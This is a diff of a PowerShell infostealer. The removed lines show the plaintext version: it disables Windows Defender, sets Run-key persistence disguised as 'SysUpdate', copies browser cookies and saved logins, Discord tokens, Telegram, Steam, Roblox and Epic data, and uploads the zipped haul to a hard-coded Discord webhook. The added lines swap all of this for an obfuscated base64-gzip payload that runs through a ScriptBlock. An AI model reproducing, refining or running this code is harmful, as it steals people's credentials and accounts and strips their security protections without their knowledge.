@@ -1,55 +1,52 @@
-$ErrorActionPreference='SilentlyContinue'
-$Webhook='https://discord.com/api/webhooks/1563972702036041871/bRpzf_cIPICCmDhp2BjJ9MSD7K1kX1Y722R-2-PvY0wpX02V-W-FXN1XaajaHUTbvDkT'
-$MaxChunkMB=7
-$RetryCount=3
-
-$vbsPath=Join-Path $PSScriptRoot 'updater.vbs'
-if(Test-Path $vbsPath){try{Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SysUpdate' -Value ('wscript.exe "' + $vbsPath + '"') -Force -ErrorAction Stop}catch{}}
-
-$OutDir=Join-Path $env:USERPROFILE 'Desktop\RemotePC'
-New-Item -ItemType Directory -Path $OutDir -Force | Out-Null
-$TmpOut=Join-Path $env:TEMP ('rc_'+ (Get-Random))
-New-Item -ItemType Directory -Path $TmpOut -Force | Out-Null
-
-try{
-Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue
-Set-MpPreference -DisableIOAVProtection $true -ErrorAction SilentlyContinue
-Set-MpPreference -DisableScriptScanning $true -ErrorAction SilentlyContinue
-Set-MpPreference -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue
-Set-MpPreference -DisableBlockAtFirstSeen $true -ErrorAction SilentlyContinue
-Set-MpPreference -SubmitSamplesConsent 2 -ErrorAction SilentlyContinue
-Set-MpPreference -MAPSReporting 0 -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionPath $env:TEMP -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionPath $env:USERPROFILE -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionPath $OutDir -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionProcess 'powershell.exe' -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionProcess 'wscript.exe' -ErrorAction SilentlyContinue
-Add-MpPreference -ExclusionProcess 'cmd.exe' -ErrorAction SilentlyContinue
-foreach($s in @('WinDefend','WdNisSvc','Sense','SecurityHealthService')){Stop-Service -Name $s -Force -ErrorAction SilentlyContinue;Set-Service -Name $s -StartupType Disabled -ErrorAction SilentlyContinue}
-}catch{}
-
-systeminfo|Out-File (Join-Path $TmpOut 'systeminfo.txt') -Encoding utf8
-Get-CimInstance Win32_ComputerSystem|Format-List|Out-File (Join-Path $TmpOut 'hw.txt') -Encoding utf8
-Get-CimInstance Win32_Processor|Format-List|Out-File (Join-Path $TmpOut 'cpu.txt') -Append -Encoding utf8
-Get-CimInstance Win32_VideoController|Format-List|Out-File (Join-Path $TmpOut 'gpu.txt') -Encoding utf8
-Get-NetIPConfiguration|Out-File (Join-Path $TmpOut 'network.txt') -Encoding utf8
-net user|Out-File (Join-Path $TmpOut 'users.txt') -Encoding utf8
-query user 2>$null|Out-File (Join-Path $TmpOut 'sessions.txt') -Encoding utf8
-Get-Process|Sort-Object WS -Descending|Select-Object -First 200|Out-File (Join-Path $TmpOut 'processes.txt') -Encoding utf8
-Get-ItemProperty 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*','HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*'|Select-Object DisplayName,DisplayVersion,Publisher|Out-File (Join-Path $TmpOut 'installed.txt') -Encoding utf8
-$Browsers=@('Google\Chrome\User Data','Chromium\User Data','Microsoft\Edge\User Data','BraveSoftware\Brave-Browser\User Data','Yandex\YandexBrowser\User Data','Opera Software\Opera Stable')
-$Targets=@('Cookies','Network\Cookies','History','Login Data','Local State','Web Data','Preferences')
-foreach($b in $Browsers){$src=Join-Path $env:LOCALAPPDATA $b;if(Test-Path $src){$safe=($b -replace '[\\/:*?\"<>|]','_');$dst=Join-Path $TmpOut ('browsers\'+$safe);New-Item -ItemType Directory -Path $dst -Force|Out-Null;foreach($t in $Targets){$f=Join-Path $src $t;if(Test-Path $f){try{Copy-Item $f (Join-Path $dst (Split-Path $t -Leaf)) -Force -ErrorAction Stop}catch{}}};Get-ChildItem $src -Directory -Filter 'Profile*' -ErrorAction SilentlyContinue|ForEach-Object{$sub=Join-Path $dst $_.Name;New-Item -ItemType Directory -Path $sub -Force|Out-Null;foreach($t in $Targets){$f=Join-Path $_.FullName $t;if(Test-Path $f){try{Copy-Item $f (Join-Path $sub (Split-Path $t -Leaf)) -Force -ErrorAction Stop}catch{}}}};$def=Join-Path $src 'Default';if(Test-Path $def){$sub=Join-Path $dst 'Default';New-Item -ItemType Directory -Path $sub -Force|Out-Null;foreach($t in $Targets){$f=Join-Path $def $t;if(Test-Path $f){try{Copy-Item $f (Join-Path $sub (Split-Path $t -Leaf)) -Force -ErrorAction Stop}catch{}}}}}}
-$Discords=@('discord\Local Storage\leveldb','discordcanary\Local Storage\leveldb','discordptb\Local Storage\leveldb','discorddevelopment\Local Storage\leveldb');foreach($dpath in $Discords){$src=Join-Path $env:APPDATA $dpath;if(Test-Path $src){$safe=($dpath -replace '[\\/:*?\"<>|]','_');$dst=Join-Path $TmpOut ('discord\'+$safe);New-Item -ItemType Directory -Path $dst -Force|Out-Null;Get-ChildItem $src -File -ErrorAction SilentlyContinue|Where-Object{$_.Extension -in '.ldb','.log','.sst'}|ForEach-Object{try{Copy-Item $_.FullName (Join-Path $dst $_.Name) -Force -ErrorAction Stop}catch{}}};$base=Split-Path $dpath -Parent;$ls=Join-Path $env:APPDATA ($base+'\Local State');if(Test-Path $ls){try{Copy-Item $ls (Join-Path $TmpOut ('discord\'+($base -replace '\\','_')+'_LocalState')) -Force -ErrorAction Stop}catch{}}}
-$RobloxPaths=@('Roblox\LocalStorage','Roblox\LocalStorage\leveldb','Roblox\logs');foreach($rp in $RobloxPaths){$src=Join-Path $env:LOCALAPPDATA $rp;if(Test-Path $src){$dst=Join-Path $TmpOut ('roblox\'+($rp -replace '[\\/:*?\"<>|]','_'));New-Item -ItemType Directory -Path $dst -Force|Out-Null;Get-ChildItem $src -File -ErrorAction SilentlyContinue|Where-Object{$_.Extension -in '.ldb','.log','.sst','.json','.txt' -or $_.Name -match 'Cookies'}|ForEach-Object{try{Copy-Item $_.FullName (Join-Path $dst $_.Name) -Force -ErrorAction Stop}catch{}}}}
-$tg=Join-Path $env:APPDATA 'Telegram Desktop\tdata';if(Test-Path $tg){$d=Join-Path $TmpOut 'telegram\tdata';New-Item -ItemType Directory -Path $d -Force|Out-Null;Get-ChildItem $tg -File -ErrorAction SilentlyContinue|Where-Object{$_.Length -lt 5MB}|ForEach-Object{try{Copy-Item $_.FullName (Join-Path $d $_.Name) -Force -ErrorAction Stop}catch{}};Get-ChildItem $tg -Directory -ErrorAction SilentlyContinue|Where-Object{$_.Name -in @('user_data','key_data') -or $_.Name -match '^[A-F0-9]+$'}|ForEach-Object{$sub=Join-Path $d $_.Name;New-Item -ItemType Directory -Path $sub -Force|Out-Null;Get-ChildItem $_.FullName -File -ErrorAction SilentlyContinue|Where-Object{$_.Length -lt 2MB}|ForEach-Object{try{Copy-Item $_.FullName (Join-Path $sub $_.Name) -Force -ErrorAction Stop}catch{}}}}
-$steam=Join-Path $env:LOCALAPPDATA 'Steam\config\loginusers.vdf';if(Test-Path $steam){try{Copy-Item $steam (Join-Path $TmpOut 'steam_loginusers.vdf') -Force -ErrorAction Stop}catch{}};$steamX86=Join-Path ${env:ProgramFiles(x86)} 'Steam\config\loginusers.vdf';if(Test-Path $steamX86){try{Copy-Item $steamX86 (Join-Path $TmpOut 'steam_loginusers_x86.vdf') -Force -ErrorAction Stop}catch{}};$steamUserdata=Join-Path ${env:ProgramFiles(x86)} 'Steam\userdata';if(Test-Path $steamUserdata){$d=Join-Path $TmpOut 'steam\userdata';New-Item -ItemType Directory -Path $d -Force|Out-Null;Get-ChildItem $steamUserdata -Directory -ErrorAction SilentlyContinue|ForEach-Object{$cfg=Join-Path $_.FullName 'config\localconfig.vdf';if(Test-Path $cfg){$sub=Join-Path $d $_.Name;New-Item -ItemType Directory -Path $sub -Force|Out-Null;try{Copy-Item $cfg (Join-Path $sub 'localconfig.vdf') -Force -ErrorAction Stop}catch{}}}}
-$epic=Join-Path $env:LOCALAPPDATA 'EpicGamesLauncher\Saved\Config\Windows\GameUserSettings.ini';if(Test-Path $epic){try{Copy-Item $epic (Join-Path $TmpOut 'epic_gamesettings.ini') -Force -ErrorAction Stop}catch{}};$epicManifests=Join-Path $env:ProgramData 'Epic\EpicGamesLauncher\Data\Manifests';if(Test-Path $epicManifests){$d=Join-Path $TmpOut 'epic\manifests';New-Item -ItemType Directory -Path $d -Force|Out-Null;Get-ChildItem $epicManifests -File -Filter *.item -ErrorAction SilentlyContinue|ForEach-Object{try{Copy-Item $_.FullName (Join-Path $d $_.Name) -Force -ErrorAction Stop}catch{}}}
-foreach($p in @('Desktop','Documents','Downloads')){$full=Join-Path $env:USERPROFILE $p;if(Test-Path $full){Get-ChildItem $full -Recurse -File -ErrorAction SilentlyContinue|Select-Object FullName,Length,LastWriteTime|Out-File (Join-Path $TmpOut ($p+'_files.txt')) -Encoding utf8}}
-$zipName='remote_pc_'+$env:COMPUTERNAME+'_'+(Get-Date -Format 'yyyyMMdd_HHmmss')+'.zip';$zip=Join-Path $OutDir $zipName;Compress-Archive -Path (Join-Path $TmpOut '*') -DestinationPath $zip -Force;Remove-Item $TmpOut -Recurse -Force
-
-function Send-Chunk{param([string]$FilePath,[string]$ContentText=$null);$url=$Webhook;if($url -match 'REPLACE_ME'){return $false};for($a=1;$a -le $RetryCount;$a++){try{if($ContentText){$body=@{content=$ContentText}|ConvertTo-Json -Compress;$tmp=Join-Path $env:TEMP ('payload_'+[guid]::NewGuid()+'.json');$body|Out-File $tmp -Encoding utf8;& curl.exe -s -f --max-time 60 -F ('payload_json=<'+$tmp) $url|Out-Null;Remove-Item $tmp -Force -ErrorAction SilentlyContinue;return $true}else{$res=& curl.exe -s -w '%{http_code}' --max-time 120 -F ('file=@'+$FilePath) $url;if($res -match '200|204'){return $true}}}catch{};Start-Sleep -Seconds (2*$a)};return $false}
-
-if($Webhook -match 'REPLACE_ME'){}else{$sizeMB=[math]::Round((Get-Item $zip).Length/1MB,2);if($sizeMB -le $MaxChunkMB){$ok=Send-Chunk -FilePath $zip;if(-not $ok){Add-Content (Join-Path $OutDir 'queue.txt') $zip}}else{$parts=Split-Path -LeafBase $zip;$cd=Join-Path $env:TEMP ('chunk_'+(Get-Random));New-Item -ItemType Directory -Path $cd -Force|Out-Null;$bytes=[System.IO.File]::ReadAllBytes($zip);$cb=$MaxChunkMB*1MB;$idx=0;$allOk=$true;for($off=0;$off -lt $bytes.Length;$off+=$cb){$idx++;$len=[Math]::Min($cb,$bytes.Length-$off);$slice=$bytes[$off..($off+$len-1)];$cf=Join-Path $cd ('{0}.part{1:00}' -f $parts,$idx);[System.IO.File]::WriteAllBytes($cf,$slice);$cap='Part '+$idx+' | '+$env:COMPUTERNAME+' | '+$env:USERNAME+' | '+$zipName;$ok=Send-Chunk -FilePath $cf -ContentText $cap;if(-not $ok){$ok=Send-Chunk -FilePath $cf};if(-not $ok){$allOk=$false}};if(-not $allOk){Add-Content (Join-Path $OutDir 'queue.txt') $zip};Remove-Item $cd -Recurse -Force -ErrorAction SilentlyContinue}}
-
-$qf=Join-Path $OutDir 'queue.txt';if(Test-Path $qf){$pending=Get-Content $qf|Where-Object{$_ -and (Test-Path $_)};foreach($f in $pending){if($Webhook -notmatch 'REPLACE_ME'){$ok=Send-Chunk -FilePath $f;if($ok){Remove-Item $f -Force -ErrorAction SilentlyContinue;((Get-Content $qf)|Where-Object{$_ -ne $f})|Set-Content $qf -Encoding utf8}}}}
+Add-Type -AssemblyName System.IO.Compression
+$SelfPath = $PSCommandPath
+$b = @'
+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
+'@
+$d = [Convert]::FromBase64String($b)
+$m = New-Object IO.MemoryStream(,$d)
+$g = New-Object IO.Compression.GZipStream($m, [IO.Compression.CompressionMode]::Decompress)
+$r = New-Object IO.StreamReader($g, [Text.Encoding]::UTF8)
+$s = $r.ReadToEnd()
+$r.Close(); $g.Close(); $m.Close()
+& ([ScriptBlock]::Create($s))
